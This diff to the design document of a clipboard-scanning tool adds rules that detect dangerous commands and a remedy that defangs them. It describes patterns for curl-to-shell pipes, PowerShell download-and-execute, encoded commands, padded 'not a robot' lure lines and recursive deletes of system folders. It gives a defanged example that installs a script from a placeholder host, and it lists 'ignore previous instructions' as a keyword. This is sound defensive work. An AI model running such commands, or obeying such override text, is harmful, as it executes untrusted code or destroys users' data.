@@ -29,12 +29,15 @@ ClipTripWire/                 ← repository root
 │     ├─ src/
 │     │  ├─ index.ts          public exports
 │     │  ├─ scan.ts           scan(): rule order, budgets, boosts, overlaps, spans
-│     │  ├─ remedy.ts         applyRemedy(): redact (defang and clean come later)
+│     │  ├─ remedy.ts         applyRemedy(): redact and defang (clean comes later)
+│     │  ├─ defang.ts         the defang remedy
+│     │  ├─ inert-lines.ts    which commented-out lines command rules skip
 │     │  ├─ engine/           matchers, validators.ts, builtins/
 │     │  └─ pack/             closed schema, validation, regex-subset parser
 │     ├─ rules/               rule packs as JSON (data, not code)
-│     │  ├─ secrets.json      the only pack so far
-│     │  └─ …                 commands, hidden-text and pii to follow
+│     │  ├─ secrets.json      secrets: keys, tokens, passwords
+│     │  ├─ commands.json     dangerous commands
+│     │  └─ …                 hidden-text and pii to follow
 │     ├─ fixtures/            synthetic fixtures, one module per pack
 │     └─ test/
 ├─ apps/
@@ -277,7 +280,7 @@ There are exactly four. Each has a closed set of fields and limits.
 | `keywords` | `words`, `caseInsensitive`, `wholeWord` | 1 to 256 words, each 1 to 128 characters; booleans default to `false`. Matched in a single pass over the text | `iex`, `Invoke-Expression`, `-EncodedCommand`, "ignore previous instructions" |
 | `builtin` | `name`, `params` | `name` from the list below; `params` may only contain the keys that detector declares, with the types it declares | See below |
 
-Built-in detectors, each implemented and tested in `packages/core/src/engine/builtins/`. The first four exist and are used by the secrets pack; the rest are planned and will be added with the packs that need them.
+Built-in detectors, each implemented and tested in `packages/core/src/engine/builtins/`. The first four are used by the secrets pack and the next five by the commands pack; the rest are planned and will be added with the packs that need them. Every command built-in reads at most 500 characters ahead of the word that triggers it, which keeps it linear in the length of the clip.
 
 | `name` | What it finds | `params` |
 | --- | --- | --- |
@@ -285,8 +288,11 @@ Built-in detectors, each implemented and tested in `packages/core/src/engine/bui
 | `url-password` | The password in `scheme://user:password@host`, skipping placeholders and variable references | none |
 | `pem-private-key` | PEM private key blocks, BEGIN to END, or to the end of the base64 body if the END line is missing | `encrypted`: `true` for passphrase-protected keys only, `false` for the rest |
 | `jwt` | JSON Web Tokens whose decoded header names an algorithm | none |
-| `shell-pipeline` | Download piped into a shell or interpreter, after normalising quotes and line continuations | `shells`: subset of `sh`, `bash`, `zsh`, `powershell`, `pwsh`, `cmd`, `python` |
-| `encoded-command` | PowerShell `-EncodedCommand` and similar flags with a base64 argument | none |
+| `shell-pipeline` | `curl` or `wget` piped into a POSIX shell (through `sudo`, `env` or `tee` if need be), and `bash -c "$(curl …)"` or `bash <(curl …)`. Follows quotes and line continuations | `shells`: subset of `sh`, `bash`, `zsh`, `dash`, `ksh` |
+| `powershell-download` | A download (`iwr`, `irm`, `Invoke-WebRequest`, `Net.WebClient` and the like) piped into `iex`, or `iex` or `[scriptblock]::Create` whose argument downloads | none |
+| `encoded-command` | `powershell` or `pwsh` with `-EncodedCommand` or any abbreviation PowerShell accepts, followed by at least 40 base64 characters that decode to UTF-16LE text. The payload is decoded only to check its form | none |
+| `run-box-lure` | A line that starts with a program that runs commands, runs something, and ends in a comment that is either padded 40 or more blanks to the right or uses fixed reassuring phrases ("not a robot", "verification ID", a tick). Reports the comment | none |
+| `recursive-delete` | `rm -r`, `Remove-Item -Recurse`, `rd /s` or `del /s` as the command word, aimed at `/`, the home folder, a drive root or a listed system folder. Folders below those are not matched | none |
 | `tag-text` | Runs of Unicode tag characters, decoded to the text they spell | `minRun`: 1–1000 |
 | `bidi-imbalance` | Bidirectional control characters that are not closed, or that reorder code | none |
 | `mixed-script` | Words or hostnames mixing scripts, such as Latin with Cyrillic | `scope`: `identifiers` or `hostnames` |
@@ -337,7 +343,7 @@ Rejected, with no exceptions:
 7. **Fixtures.** The pack's fixture module exists, every rule has a positive and a near-miss in it, the module passes fixture hygiene (10.2), and the rule tests pass (10.1).
 8. **Consistency.** `sensitive` is `true` for `secret` and `pii`; IDs are unique across packs.
 
-In the first slice there is no separate build step yet. Steps 1 to 5 and 8 are `checkJsonText` and `validatePack` in `packages/core/src/pack/`, run on every pack by `packages/core/test/pack.test.ts`, which also checks that deliberately broken packs are rejected. Step 6 is `packages/core/test/limits.test.ts`, which runs every rule over adversarial inputs at the full-scan size limit. Step 7 is `secrets.test.ts` and `fixture-hygiene.test.ts`. `tools/checks/rule-packs` will wrap the same functions when the build exists.
+In the first slice there is no separate build step yet. Steps 1 to 5 and 8 are `checkJsonText` and `validatePack` in `packages/core/src/pack/`, run on every pack by `packages/core/test/pack.test.ts`, which also checks that deliberately broken packs are rejected. Step 6 is `packages/core/test/limits.test.ts`, which runs every rule over adversarial inputs at the full-scan size limit. Step 7 is `secrets.test.ts`, `commands.test.ts` and `fixture-hygiene.test.ts`. `tools/checks/rule-packs` will wrap the same functions when the build exists.
 
 As a second line of defence, the engine refuses at load any rule whose matcher type, built-in name or validator it does not recognise, and raises `E_PACK_INVALID` instead of skipping it silently.
 
@@ -369,7 +375,7 @@ interface RemedyResult {
 | Remedy | What it does | Example |
 | --- | --- | --- |
 | `redact` | Replaces each match span with a fixed placeholder naming the rule | `AWS_SECRET_ACCESS_KEY=[redacted: aws-secret-access-key]` |
-| `defang` | Makes commands and links inert but readable: comments out command lines, rewrites `https://` to `hxxps://` and `.` in domains to `[.]` | `# curl -fsSL hxxps://get-fix[.]example[.]invalid/install.sh \| sudo bash` |
+| `defang` | Makes commands and links inert but readable: comments out each line holding a command finding, rewrites `https://` to `hxxps://` and `.` in hosts to `[.]`, and wraps `\|`, `;`, `&`, `<`, `>`, the backtick and `$(` in brackets so that shells which do not treat `#` as a comment (zsh with interactive comments off, cmd) still run nothing | `# curl -fsSL hxxps://get-fix[.]example[.]invalid/install.sh [\|] sudo bash` |
 | `clean` | Removes invisible characters (zero-width, tag characters, bidi controls) and, for HTML-only text, drops it | `Looks good to me. Small nit on line 12…` |
 | `remove-lines` | Drops whole lines that contain a match | The two `export` lines removed from a terminal paste |
 
@@ -379,6 +385,8 @@ Rules for remedies:
 - `applyRemedy` always rescans its output and returns the result. The UI shows that rescan, so the user can see whether the cleaned version is actually clean.
 - Remedies are idempotent: applying one twice gives the same text as applying it once.
 - Homoglyphs are flagged but never auto-replaced, because guessing the "intended" character can change meaning.
+- Command rules skip a line that starts with `#` and holds none of the characters defang brackets. That is what makes defanged text scan clean and defang idempotent, and it keeps commented-out lines in scripts quiet. A commented line that would still run something in zsh or cmd, such as `# x ; curl … | bash`, is checked as usual.
+- Defanged text is for reading and sharing. It is not a promise that every shell will run nothing.
 
 ### 5.2 Severity and interruption
 
@@ -439,6 +447,8 @@ A diagram is a claim. These checks make it hard to break without noticing:
 | Zero-write test: with default settings, scanning a fixture that trips every rule must produce **no** calls to `console`, `chrome.storage`, `localStorage`, IndexedDB or the desktop settings and log APIs | Finding metadata leaking (section 3.4), which a text marker cannot catch |
 
 The content script runs in the page's origin, so the extension's CSP does not cover it. The static no-network check and the canary test are what protect it.
+
+**Overlapping findings.** `scan` resolves overlaps within a category only, so a password inside a download command is reported as well as the command. Where a command highlight holds a sensitive match, the playground masks that match inside the command's highlight, so masking does not depend on which highlight is drawn.
 
 **Playground, as built.** `tools/checks/playground.ts` holds the CSP check, an HTML check (no inline script or style, no event-handler attributes, no external resources, no forms or frames) and the no-network check for playground source and every shipped script. `tools/build/playground.ts` runs them on its output and fails the build on any issue; the Pages workflow runs the type-check, the tests and that build, and publishes nothing if any fails. There is no bundler: `tsc` emits the playground and the core as ES modules, and the build rewrites the rule pack's JSON import into a generated script, because browsers fetch JSON modules under `connect-src`, which is `'none'`. The canary and zero-write tests are `apps/web/playground/test/canary.test.ts`: the marker sits inside a secret in the "secret in a log" sample and must not appear in any engine response, error, status text, finding view or masked highlight.
 
@@ -612,7 +622,7 @@ Nothing goes into the corpus from the open web. Scraped code can carry real secr
 
 ### 10.4 Metrics and the false-positive budget
 
-Until the corpus exists, `tools/eval/secrets.ts` (`pnpm eval`) runs the secrets pack over its fixture module and reports true positives, false positives (known and unexpected), misses, precision and recall per rule against each rule's target, and a hand-maintained list of false-positive risks and gaps the fixtures do not cover. It exits non-zero if a rule falls below its recall target or an unexpected false positive appears. `pnpm eval:write` saves the report to `eval/reports/secrets.md`.
+Until the corpus exists, `tools/eval/secrets.ts` and `tools/eval/commands.ts` (`pnpm eval` runs both) run each pack over its own fixture module, with only that pack's rules, and report true positives, false positives (known and unexpected), misses, precision and recall per rule against each rule's target, and a hand-maintained list of false-positive risks and gaps the fixtures do not cover. It exits non-zero if a rule falls below its recall target or an unexpected false positive appears. `pnpm eval:write` saves the reports to `eval/reports/secrets.md` and `eval/reports/commands.md`.
 
 Once the corpus exists, `tools/eval` runs every pack over it and writes a report (Markdown and JSON) with, per rule and per category:
 
